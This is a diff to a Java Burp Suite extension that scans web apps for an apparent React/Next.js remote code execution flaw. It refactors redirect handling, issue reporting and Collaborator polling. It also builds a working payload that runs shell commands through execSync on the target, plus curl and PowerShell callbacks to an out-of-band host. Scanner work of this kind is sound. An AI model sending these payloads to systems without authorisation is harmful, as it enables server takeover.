@@ -6,20 +6,20 @@ import burp.IBurpCollaboratorInteraction;
 import burp.IExtensionHelpers;
 import burp.IHttpRequestResponse;
 import burp.IHttpService;
-import burp.IRequestInfo;
 import burp.IResponseInfo;
+import burp.IScanIssue;
+import burp.React2ShellIssue;
 import burp.model.ScanOptions;
 import burp.model.ScanResult;
 
+import java.net.URL;
 import java.nio.charset.StandardCharsets;
 import java.util.ArrayList;
 import java.util.Base64;
-import java.util.HashSet;
 import java.util.List;
 import java.util.Locale;
 import java.util.Map;
 import java.util.Random;
-import java.util.Set;
 import java.util.concurrent.Executors;
 import java.util.concurrent.ScheduledExecutorService;
 import java.util.concurrent.ThreadFactory;
@@ -59,9 +59,6 @@ public class React2ShellScanner {
                 }
             });
 
-    /** Recommended Collaborator polling delay in seconds (covers DNS propagation). */
-    private static final long COLLABORATOR_POLL_DELAY_SECONDS = 60L;
-
     public React2ShellScanner(IBurpExtenderCallbacks callbacks, IExtensionHelpers helpers) {
         this.callbacks = callbacks;
         this.helpers = helpers;
@@ -78,11 +75,19 @@ public class React2ShellScanner {
 
     /**
      * Executes a scan against the provided service and path using the given options.
+     *
+     * <p>When {@code basePath} is non-blank (e.g. from Active Scan or context-menu
+     * invocations), it takes precedence over {@code options.getPath()} so probes
+     * target the scanned request's own endpoint rather than the tab's path field.</p>
      */
     public ScanResult scan(IHttpService service, String basePath, ScanOptions options) {
-        String pathToTest = options.getPath() != null ? options.getPath() : "/";
-        if (pathToTest.trim().isEmpty()) {
-            pathToTest = "/";
+        String pathToTest = (basePath != null && !basePath.trim().isEmpty())
+                ? basePath.trim()
+                : (options.getPath() != null && !options.getPath().trim().isEmpty()
+                        ? options.getPath().trim()
+                        : "/");
+        if (!pathToTest.startsWith("/")) {
+            pathToTest = "/" + pathToTest;
         }
 
         IBurpCollaboratorClientContext collaboratorContext = null;
@@ -93,39 +98,52 @@ public class React2ShellScanner {
                 if (collaboratorContext != null) {
                     collaboratorPayload = collaboratorContext.generatePayload(true);
                 }
-            } catch (Exception ignored) {
+            } catch (Exception e) {
+                callbacks.printError("React2Shell Collaborator initialization failed: " + e.getMessage());
             }
         }
 
+        String resolvedCommand = resolveCommand(options, collaboratorPayload);
         long started = System.nanoTime();
         try {
-            Attempt firstAttempt = sendOnce(service, pathToTest, options, collaboratorPayload);
+            Attempt firstAttempt = sendOnce(service, pathToTest, options, resolvedCommand);
             if (firstAttempt == null) {
                 return new ScanResult(false, true, "Request failed to send", null,
-                        elapsedMs(started), -1, null, pathToTest, options.getCommand(), false, null);
+                        elapsedMs(started), -1, null, pathToTest, resolvedCommand, false, null);
+            }
+            if (firstAttempt.errored) {
+                scheduleCollaboratorCheck(firstAttempt, pathToTest, collaboratorContext,
+                        collaboratorPayload, options.getCollaboratorWaitSeconds());
+                return toResult(firstAttempt, started, pathToTest, firstAttempt.commandUsed);
             }
             if (firstAttempt.vulnerable || !options.isFollowRedirects()
+                    || firstAttempt.statusCode < 300 || firstAttempt.statusCode >= 400
                     || firstAttempt.redirectLocation == null) {
-                scheduleCollaboratorCheck(firstAttempt, collaboratorContext, collaboratorPayload,
-                        options.getCollaboratorWaitSeconds());
+                scheduleCollaboratorCheck(firstAttempt, pathToTest, collaboratorContext,
+                        collaboratorPayload, options.getCollaboratorWaitSeconds());
                 return toResult(firstAttempt, started, pathToTest, firstAttempt.commandUsed);
             }
 
-            // Follow same-host redirects if requested.
-            IHttpService redirectService = deriveServiceFromLocation(service, firstAttempt.redirectLocation);
-            String redirectPath = derivePathFromLocation(firstAttempt.redirectLocation);
-            Attempt redirectedAttempt = sendOnce(redirectService, redirectPath, options, collaboratorPayload);
-            if (redirectedAttempt == null) {
-                scheduleCollaboratorCheck(firstAttempt, collaboratorContext, collaboratorPayload,
-                        options.getCollaboratorWaitSeconds());
+            // Follow redirects only when they resolve to the exact same scheme, host, and port.
+            String redirectPath = resolveSameOriginRedirect(service, pathToTest, firstAttempt.redirectLocation);
+            if (redirectPath == null) {
+                scheduleCollaboratorCheck(firstAttempt, pathToTest, collaboratorContext,
+                        collaboratorPayload, options.getCollaboratorWaitSeconds());
                 return toResult(firstAttempt, started, pathToTest, firstAttempt.commandUsed);
             }
-            scheduleCollaboratorCheck(redirectedAttempt, collaboratorContext, collaboratorPayload,
-                    options.getCollaboratorWaitSeconds());
+
+            Attempt redirectedAttempt = sendOnce(service, redirectPath, options, resolvedCommand);
+            if (redirectedAttempt == null) {
+                scheduleCollaboratorCheck(firstAttempt, pathToTest, collaboratorContext,
+                        collaboratorPayload, options.getCollaboratorWaitSeconds());
+                return toResult(firstAttempt, started, pathToTest, firstAttempt.commandUsed);
+            }
+            scheduleCollaboratorCheck(redirectedAttempt, redirectPath, collaboratorContext,
+                    collaboratorPayload, options.getCollaboratorWaitSeconds());
             return toResult(redirectedAttempt, started, redirectPath, redirectedAttempt.commandUsed);
         } catch (Exception e) {
             return new ScanResult(false, true, "Unexpected error: " + e.getMessage(), null,
-                    elapsedMs(started), -1, null, pathToTest, options.getCommand(), false, null);
+                    elapsedMs(started), -1, null, pathToTest, resolvedCommand, false, null);
         }
     }
 
@@ -164,9 +182,64 @@ public class React2ShellScanner {
         return body.contains("\"resolved_model\"") || body.contains("$@");
     }
 
+    /**
+     * Reports a Burp Scanner issue only when the scan confirmed a vulnerability
+     * (and did not error), deduplicating against existing issues at the same URL.
+     *
+     * <p>Passive {@code Information} issues do not suppress reporting a {@code High}
+     * issue, and a Collaborator-confirmed finding is still added if only a
+     * non-Collaborator {@code High} issue exists at that URL.</p>
+     */
+    public void reportIssueIfVulnerable(ScanResult result) {
+        if (result == null || !result.isVulnerable() || result.isErrored()
+                || result.getRequestResponse() == null) {
+            return;
+        }
+        React2ShellIssue candidate = new React2ShellIssue(result.getRequestResponse(), helpers, result);
+        URL candidateUrl = candidate.getUrl();
+        String prefix = candidateUrl != null
+                ? candidateUrl.getProtocol() + "://" + candidateUrl.getHost()
+                : null;
+        IScanIssue[] existingIssues = callbacks.getScanIssues(prefix);
+        if (existingIssues != null) {
+            for (IScanIssue existing : existingIssues) {
+                if (existing == null) {
+                    continue;
+                }
+                if (!candidate.getIssueName().equals(existing.getIssueName())) {
+                    continue;
+                }
+                if (!React2ShellIssue.sameUrl(existing.getUrl(), candidateUrl)) {
+                    continue;
+                }
+                if (React2ShellIssue.severityRank(existing.getSeverity())
+                        < React2ShellIssue.severityRank(candidate.getSeverity())) {
+                    continue;
+                }
+                if (result.isCollaboratorHit() && !React2ShellIssue.isCollaboratorIssue(existing)) {
+                    continue;
+                }
+                return;
+            }
+        }
+        callbacks.addScanIssue(candidate);
+    }
+
     // -----------------------------------------------------------------------
     // Internal helpers
     // -----------------------------------------------------------------------
+
+    private String resolveCommand(ScanOptions options, String collaboratorPayload) {
+        if (options.getMode() != ScanOptions.Mode.POC_REDIRECT) {
+            return null;
+        }
+        if (options.isUseCollaborator() && collaboratorPayload != null) {
+            return options.isWindowsPayload()
+                    ? "powershell -c \"iwr https://" + collaboratorPayload + "\""
+                    : "curl https://" + collaboratorPayload;
+        }
+        return options.getEffectiveCommand();
+    }
 
     private ScanResult toResult(Attempt attempt, long started, String path, String commandUsed) {
         long duration = elapsedMs(started);
@@ -181,32 +254,30 @@ public class React2ShellScanner {
     }
 
     private Attempt sendOnce(IHttpService service, String path, ScanOptions options,
-                              String collaboratorPayload) {
-        String commandToUse = options.getCommand();
-        if (options.isUseCollaborator() && options.getMode() == ScanOptions.Mode.POC_REDIRECT
-                && collaboratorPayload != null) {
-            if (options.isWindowsPayload()) {
-                commandToUse = "powershell -c \"iwr https://" + collaboratorPayload + "\"";
-            } else {
-                commandToUse = "curl https://" + collaboratorPayload;
-            }
-        }
-
+                              String commandToUse) {
         Payload payload = options.getMode() == ScanOptions.Mode.SAFE_CHECK
                 ? buildSafePayload()
-                : buildPocPayload(options.isWindowsPayload(), commandToUse);
+                : buildPocPayload(commandToUse);
 
         List<String> headers = buildHeaders(service, path, payload.contentType,
                 payload.body.length, options.getExtraHeaders());
         byte[] request = helpers.buildHttpMessage(headers, payload.body);
 
         IHttpRequestResponse message = callbacks.makeHttpRequest(service, request);
-        if (message == null || message.getResponse() == null) {
-            return new Attempt(false, true, "No response (timeout?)", null, -1,
-                    null, null, commandToUse, false, null);
+        if (message == null || message.getResponse() == null || message.getResponse().length == 0) {
+            IHttpRequestResponse fallback = message != null ? callbacks.saveBuffersToTempFiles(message) : null;
+            return new Attempt(false, true, "No response received (timeout or dropped connection).",
+                    null, -1, null, null, commandToUse, false, null, fallback);
         }
 
         IResponseInfo responseInfo = helpers.analyzeResponse(message.getResponse());
+        if (responseInfo == null || responseInfo.getStatusCode() <= 0) {
+            IHttpRequestResponse fallback = callbacks.saveBuffersToTempFiles(message);
+            int badStatus = responseInfo == null ? -1 : responseInfo.getStatusCode();
+            return new Attempt(false, true, "No valid HTTP response (timeout or dropped connection).",
+                    null, badStatus, null, null, commandToUse, false, null, fallback);
+        }
+
         String body = getBodyAsString(message.getResponse(), responseInfo);
         boolean vulnerable = isVulnerable(responseInfo, body, options.getMode(), commandToUse);
 
@@ -218,7 +289,7 @@ public class React2ShellScanner {
 
         IHttpRequestResponse persistent = callbacks.saveBuffersToTempFiles(message);
         return new Attempt(vulnerable, false, msg, persistent, responseInfo.getStatusCode(),
-                redirectLocation, evidence, commandToUse, false, null);
+                redirectLocation, evidence, commandToUse, false, null, persistent);
     }
 
     private List<String> buildHeaders(IHttpService service, String path, String contentType,
@@ -226,8 +297,8 @@ public class React2ShellScanner {
         List<String> headers = new ArrayList<>();
         String normalizedPath = path.startsWith("/") ? path : "/" + path;
         headers.add("POST " + normalizedPath + " HTTP/1.1");
-        headers.add("Host: " + service.getHost());
-        headers.add("User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 react2shellburp/0.1.2");
+        headers.add("Host: " + formatHostHeader(service));
+        headers.add("User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 react2shellburp/0.1.3");
         headers.add("Accept: */*");
         headers.add("Content-Type: " + contentType);
         headers.add("Content-Length: " + contentLength);
@@ -243,6 +314,18 @@ public class React2ShellScanner {
             }
         }
         return headers;
+    }
+
+    static String formatHostHeader(IHttpService service) {
+        String host = service.getHost();
+        if (host.contains(":") && !host.startsWith("[")) {
+            host = "[" + host + "]";
+        }
+        int port = service.getPort();
+        boolean standardPort = ("http".equalsIgnoreCase(service.getProtocol()) && port == 80)
+                || ("https".equalsIgnoreCase(service.getProtocol()) && port == 443)
+                || port <= 0;
+        return standardPort ? host : host + ":" + port;
     }
 
     private boolean isVulnerable(IResponseInfo responseInfo, String body,
@@ -273,8 +356,10 @@ public class React2ShellScanner {
                 if (redirectHeader == null) {
                     return false;
                 }
-                // Default math command returns 11111; otherwise just require a redirect action.
-                if (command != null && command.contains("41*271") && !redirectHeader.contains("11111")) {
+                // Default math/echo commands return 11111; otherwise just require a redirect action.
+                if (command != null
+                        && (command.contains("41*271") || command.contains("echo 11111"))
+                        && !redirectHeader.contains("11111")) {
                     return false;
                 }
                 return redirectHeader.contains("/login?a=");
@@ -320,16 +405,26 @@ public class React2ShellScanner {
                 "multipart/form-data; boundary=" + boundary);
     }
 
-    private Payload buildPocPayload(boolean windows, String command) {
+    private Payload buildPocPayload(String command) {
         String boundary = "----WebKitFormBoundaryx8jO2oVc6SWP3Sad";
-        String cmd = command == null || command.trim().isEmpty()
-                ? (windows ? "powershell -c \"echo 11111\"" : "echo $((41*271))")
+        String cmd = (command == null || command.trim().isEmpty())
+                ? ScanOptions.DEFAULT_UNIX_COMMAND
                 : command.trim();
 
-        // Mimic script.sh: collapse newlines to pipe-separated so it survives the redirect header.
-        String sanitizedCmd = cmd.replace("\\", "\\\\").replace("'", "\\'");
+        // Escape first for the JS single-quoted execSync('...') argument, then for
+        // the surrounding JSON "_prefix":"..." string literal (so quotes/backslashes
+        // in commands like `powershell -c "echo 11111"` never break JSON.parse).
+        String jsEscaped = cmd
+                .replace("\r", " ")
+                .replace("\n", " ")
+                .replace("\\", "\\\\")
+                .replace("'", "\\'");
+        String jsonSafeCmd = jsEscaped
+                .replace("\\", "\\\\")
+                .replace("\"", "\\\"");
+
         String prefixPayload =
-                "var res=process.mainModule.require('child_process').execSync('" + sanitizedCmd + "')"
+                "var res=process.mainModule.require('child_process').execSync('" + jsonSafeCmd + "')"
                 + ".toString().trim().replace(/\\\\n/g,' | ');;throw Object.assign(new Error('NEXT_REDIRECT'),"
                 + "{digest: `NEXT_REDIRECT;push;/login?a=${res};307;`});";
         String part0 = "{\"then\":\"$1:__proto__:then\",\"status\":\"resolved_model\",\"reason\":-1,"
@@ -361,31 +456,15 @@ public class React2ShellScanner {
     // -----------------------------------------------------------------------
 
     /**
-     * Schedules a deferred Collaborator interaction poll instead of blocking
-     * the calling thread with {@code Thread.sleep}.
+     * Schedules a deferred Collaborator interaction poll using the caller-provided
+     * delay from {@link ScanOptions#getCollaboratorWaitSeconds()}.
      *
-     * <p>Previously, {@code Thread.sleep(options.getCollaboratorWaitSeconds() * 1000L)}
-     * was called directly. When triggered from {@code doActiveScan}, the
-     * calling thread is one of Burp's internal scanner threads. A 6-second
-     * sleep (the prior default) could stall concurrent scan throughput, and
-     * 6 seconds is far below the 30–60 seconds typically required for DNS
-     * propagation and Collaborator callback delivery.</p>
-     *
-     * <p>This method returns immediately. The scheduled task fires after
-     * {@value #COLLABORATOR_POLL_DELAY_SECONDS} seconds, fetches interactions,
-     * and calls {@link IBurpExtenderCallbacks#addScanIssue} if a hit is
-     * confirmed. The initial {@link ScanResult} already returned to Burp is
-     * left unchanged; the deferred issue appears as a separate (additional)
-     * finding.</p>
-     */
-    /**
-     * @param delaySeconds the user-configured wait time from
-     *                     {@link ScanOptions#getCollaboratorWaitSeconds()}.
-     *                     Previously this method ignored the UI setting and
-     *                     always used the hardcoded {@link #COLLABORATOR_POLL_DELAY_SECONDS}
-     *                     constant, making the spinner non-functional.
+     * <p>Uses {@link IBurpCollaboratorClientContext#fetchCollaboratorInteractionsFor(String)}
+     * so DNS/HTTP interactions are matched accurately by Burp rather than checking
+     * whether raw properties contain the full payload hostname.</p>
      */
     private void scheduleCollaboratorCheck(Attempt attempt,
+                                            String testedPath,
                                             IBurpCollaboratorClientContext collaboratorContext,
                                             String payload,
                                             long delaySeconds) {
@@ -393,38 +472,62 @@ public class React2ShellScanner {
             return;
         }
 
-        // Capture a snapshot of the fields we need in the scheduled lambda.
-        final IHttpRequestResponse rr = attempt.requestResponse;
+        final IHttpRequestResponse rr = attempt.requestResponse != null
+                ? attempt.requestResponse
+                : attempt.fallbackRequestResponse;
+        if (rr == null) {
+            return;
+        }
         final String evidence0 = attempt.evidence;
+        final int status0 = attempt.statusCode;
+        final String command0 = attempt.commandUsed;
 
         scheduledExecutor.schedule(() -> {
             try {
                 List<IBurpCollaboratorInteraction> interactions =
-                        collaboratorContext.fetchAllCollaboratorInteractions();
-                Set<String> hits = new HashSet<>();
-                String[] props = {"interaction_id", "protocol", "client_ip",
-                                  "request", "response", "query_type"};
+                        collaboratorContext.fetchCollaboratorInteractionsFor(payload);
+                if (interactions == null || interactions.isEmpty()) {
+                    return;
+                }
+                List<String> summaries = new ArrayList<>();
+                String[] detailProps = {"type", "protocol", "interaction_id", "client_ip", "query_type", "time_stamp"};
                 for (IBurpCollaboratorInteraction interaction : interactions) {
-                    for (String name : props) {
+                    if (interaction == null) {
+                        continue;
+                    }
+                    List<String> parts = new ArrayList<>();
+                    for (String name : detailProps) {
                         String value = interaction.getProperty(name);
-                        if (value != null && value.contains(payload)) {
-                            hits.add(name + ": " + value);
+                        if (value != null && !value.isEmpty()) {
+                            parts.add(name + ": " + value);
                         }
                     }
+                    if (parts.isEmpty()) {
+                        Map<String, String> all = interaction.getProperties();
+                        if (all != null) {
+                            for (Map.Entry<String, String> entry : all.entrySet()) {
+                                if (!"request".equals(entry.getKey()) && !"response".equals(entry.getKey())
+                                        && entry.getValue() != null && !entry.getValue().isEmpty()) {
+                                    parts.add(entry.getKey() + ": " + entry.getValue());
+                                }
+                            }
+                        }
+                    }
+                    summaries.add(parts.isEmpty() ? "interaction recorded" : String.join(", ", parts));
                 }
-                if (!hits.isEmpty()) {
-                    String collabEvidence = "Collaborator hit for payload " + payload
-                            + " -> " + String.join("; ", hits);
-                    String combinedEvidence = evidence0 != null
-                            ? evidence0 + " | " + collabEvidence
-                            : collabEvidence;
-                    ScanResult confirmedResult = new ScanResult(
-                            true, false,
-                            "Endpoint confirmed vulnerable via Collaborator callback.",
-                            rr, 0L, -1, combinedEvidence, null, null, true, collabEvidence);
-                    callbacks.addScanIssue(
-                            new burp.React2ShellIssue(rr, helpers, confirmedResult));
-                }
+                String collabEvidence = "Collaborator hit (" + interactions.size()
+                        + ") for payload " + payload + " -> " + String.join(" | ", summaries);
+                String combinedEvidence = evidence0 != null
+                        ? evidence0 + " | " + collabEvidence
+                        : collabEvidence;
+                ScanResult confirmedResult = new ScanResult(
+                        true, false,
+                        "Endpoint confirmed vulnerable via Collaborator callback.",
+                        rr, 0L, status0, combinedEvidence, testedPath, command0, true, collabEvidence);
+                reportIssueIfVulnerable(confirmedResult);
+                callbacks.printOutput(
+                        "React2Shell Collaborator confirmed vulnerability at " + testedPath
+                        + " (" + payload + ")");
             } catch (Exception e) {
                 callbacks.printError(
                         "React2Shell Collaborator poll failed: " + e.getMessage());
@@ -436,29 +539,45 @@ public class React2ShellScanner {
     // Utility helpers
     // -----------------------------------------------------------------------
 
-    private IHttpService deriveServiceFromLocation(IHttpService baseService, String location) {
-        // If the location is absolute, honour scheme/port if present.
+    /**
+     * Resolves {@code location} against {@code baseService} and {@code currentPath},
+     * preserving the original port on relative redirects and returning {@code null}
+     * if the redirect points to a different scheme, host, or port.
+     */
+    static String resolveSameOriginRedirect(IHttpService baseService, String currentPath, String location) {
+        if (baseService == null || location == null || location.trim().isEmpty()) {
+            return null;
+        }
         try {
-            java.net.URL url = new java.net.URL(
-                    location.startsWith("http")
-                            ? location
-                            : baseService.getProtocol() + "://" + baseService.getHost() + location);
-            boolean https = url.getProtocol().equalsIgnoreCase("https");
-            int port = url.getPort() == -1 ? (https ? 443 : 80) : url.getPort();
-            return helpers.buildHttpService(url.getHost(), port, https);
+            String normalizedCurrent = (currentPath == null || currentPath.isEmpty())
+                    ? "/"
+                    : (currentPath.startsWith("/") ? currentPath : "/" + currentPath);
+            int basePort = effectivePort(baseService.getProtocol(), baseService.getPort());
+            URL baseUrl = new URL(baseService.getProtocol(), baseService.getHost(), basePort, normalizedCurrent);
+            URL resolved = new URL(baseUrl, location.trim());
+
+            if (!baseUrl.getProtocol().equalsIgnoreCase(resolved.getProtocol())) {
+                return null;
+            }
+            if (!baseUrl.getHost().equalsIgnoreCase(resolved.getHost())) {
+                return null;
+            }
+            int resolvedPort = effectivePort(resolved.getProtocol(), resolved.getPort());
+            if (basePort != resolvedPort) {
+                return null;
+            }
+            String file = resolved.getFile();
+            return (file == null || file.isEmpty()) ? "/" : file;
         } catch (Exception e) {
-            return baseService;
+            return null;
         }
     }
 
-    private String derivePathFromLocation(String location) {
-        try {
-            java.net.URL url = new java.net.URL(location);
-            return url.getFile().isEmpty() ? "/" : url.getFile();
-        } catch (Exception e) {
-            // If relative, return as-is.
-            return location.startsWith("/") ? location : "/" + location;
+    private static int effectivePort(String protocol, int port) {
+        if (port > 0) {
+            return port;
         }
+        return "https".equalsIgnoreCase(protocol) ? 443 : 80;
     }
 
     private String getBodyAsString(byte[] message, IResponseInfo info) {
@@ -528,6 +647,7 @@ public class React2ShellScanner {
         private final boolean errored;
         private final String message;
         private final IHttpRequestResponse requestResponse;
+        private final IHttpRequestResponse fallbackRequestResponse;
         private final int statusCode;
         private final String redirectLocation;
         private String evidence;
@@ -538,11 +658,13 @@ public class React2ShellScanner {
         Attempt(boolean vulnerable, boolean errored, String message,
                 IHttpRequestResponse requestResponse, int statusCode,
                 String redirectLocation, String evidence, String commandUsed,
-                boolean collaboratorHit, String collaboratorEvidence) {
+                boolean collaboratorHit, String collaboratorEvidence,
+                IHttpRequestResponse fallbackRequestResponse) {
             this.vulnerable = vulnerable;
             this.errored = errored;
             this.message = message;
             this.requestResponse = requestResponse;
+            this.fallbackRequestResponse = fallbackRequestResponse;
             this.statusCode = statusCode;
             this.redirectLocation = redirectLocation;
             this.evidence = evidence;
